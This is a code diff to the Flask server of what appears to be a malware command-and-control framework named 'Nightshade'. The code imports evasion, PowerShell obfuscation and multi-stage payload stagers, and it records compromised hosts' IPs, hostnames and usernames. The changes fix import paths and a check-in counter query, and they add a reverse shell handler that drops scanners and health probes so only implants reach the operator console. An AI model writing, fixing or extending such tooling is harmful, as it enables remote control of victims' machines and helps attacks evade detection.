@@ -20,10 +20,10 @@ from collections import OrderedDict
 
 from flask import Flask, request, send_file, jsonify, abort, Response
 
-from ..core.crypto import NightshadeCrypto
-from ..core.evasion import EvasionGenerator
-from ..core.obfuscation import PSObfuscator
-from ..payloads.stager import Stage0Generator, Stage1Generator, Stage2Generator
+from core.crypto import NightshadeCrypto
+from core.evasion import EvasionGenerator
+from core.obfuscation import PSObfuscator
+from payloads.stager import Stage0Generator, Stage1Generator, Stage2Generator
 from .protocol import SessionManager, parse_message, build_checkin_payload
 
 # ANSI color codes
@@ -140,7 +140,7 @@ def _log_session(sid: str, ip: str, hostname: str, username: str):
         conn.execute(
             "INSERT OR REPLACE INTO sessions (session_id, ip, hostname, username, first_seen, last_seen, checkin_count) "
             "VALUES (?,?,?,?,COALESCE((SELECT first_seen FROM sessions WHERE session_id=?),?),"
-            "COALESCE((SELECT checkin_count FROM sessions WHERE session_id=?)+1,1))",
+            "COALESCE((SELECT checkin_count FROM sessions WHERE session_id=?),0)+1)",
             (sid, ip, hostname, username, sid, now, sid),
         )
         conn.commit()
@@ -208,7 +208,19 @@ def _reverse_shell_worker(client_socket, addr, session_id=""):
 
     try:
         client_socket.settimeout(0.5)
-        buf = b""
+
+        # Probe-on-connect: a real implant sends a banner immediately. Anything
+        # that stays silent (port scanners, TCP health checks, the platform
+        # liveness probe) is dropped so it never takes over the console prompt.
+        try:
+            banner = client_socket.recv(256)
+        except (socket.timeout, OSError):
+            banner = b""
+        if not banner or not banner.startswith(b"NIGHTSHADE"):
+            print(f"{C.DM}[*] Dropped non-implant connection from {addr[0]}:{addr[1]}{C.RS}")
+            return
+        print(f"{C.DM}[*] Implant banner: {banner[:40]!r}{C.RS}")
+
         while True:
             try:
                 cmd_input = input(f" {C.H}nightshade[{sid_display}]>{C.RS} ").strip()
